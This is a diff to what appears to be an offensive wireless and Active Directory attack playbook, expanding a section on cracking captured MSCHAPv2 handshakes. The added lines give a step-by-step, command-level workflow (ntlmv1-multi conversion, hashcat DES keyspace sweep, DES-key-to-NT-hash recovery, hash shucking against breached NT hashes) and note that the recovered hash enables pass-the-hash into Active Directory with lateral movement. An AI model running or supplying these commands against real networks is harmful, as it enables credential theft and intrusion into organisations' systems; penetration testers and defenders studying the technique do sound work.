@@ -100,10 +100,20 @@ hashcat -m 5500 mschap.hash rockyou.txt -r rules/OneRuleToRuleThemAll.rule -w 3
 # asleap: dictionary vs MSCHAPv2/LEAP challenge-response
 asleap -C <challenge> -R <response> -W rockyou.txt
 
-# NT-hash recovery (structural): MSCHAPv2 reduces to recovering the NT hash via 3x DES;
-#   the third DES key has ~2^21 keyspace -> crack.sh recovers the NT hash near-deterministically.
-#   Reformat the MSCHAPv2 capture to the crack.sh NETNTLM / "$99$" token per their site.
-# The NT hash alone enables pass-the-hash into AD (coordinate with godmode-active-directory).
+# NT-hash recovery (structural, Marlinspike/Hulton 2012; MSRC 2012-08-20):
+#   NT hash (16 B) is zero-padded to 21 B and split into three 7-byte DES keys that each encrypt
+#   the same 8-byte challenge hash. K1 and K2 are full 56-bit keys, found together in one 2^56
+#   DES sweep; K3 carries only 2 unknown NT-hash bytes (2^16), so it falls instantly.
+#   crack.sh, the hosted service for this, has been down since at least 2022 (OKIOK, 2024-04-22).
+#   Self-hosted path with ntlmv1-multi + hashcat-utils (a full 2^56 search; plan for multi-GPU time):
+ntlmv1-multi --mschapv2 '<capture in John MSCHAPv2 format>' --hashcat          # CT1/CT2 lines + CT3 (last 2 NT bytes)
+hashcat -m 14000 -a 3 -1 charsets/DES_full.charset --hex-charset des.txt ?1?1?1?1?1?1?1?1   # DES (PT = $salt, key = $pass)
+#   deskey_to_ntlm.pl (hashcat-utils) turns each DES key into 7 NT-hash bytes; append CT3 -> full NT hash
+# Shuck against known NT hashes (breach lists, other captures) instead of passwords:
+hashcat -m 27000 mschap.hash nt-candidates.txt                                  # NetNTLMv1 / NetNTLMv1+ESS (NT)
+# Mandiant's 2026 Net-NTLMv1 rainbow tables need the fixed challenge 1122334455667788; MSCHAPv2's
+#   challenge hash includes the client's random peer challenge (RFC 2759), so they do not apply here.
+# The NT hash alone enables pass-the-hash into AD (coordinate with godmode-ad-recon and godmode-lateral-movement).
 ```
 
 ## 7. Online password spray (no evil-twin) — air-hammer / crEAP
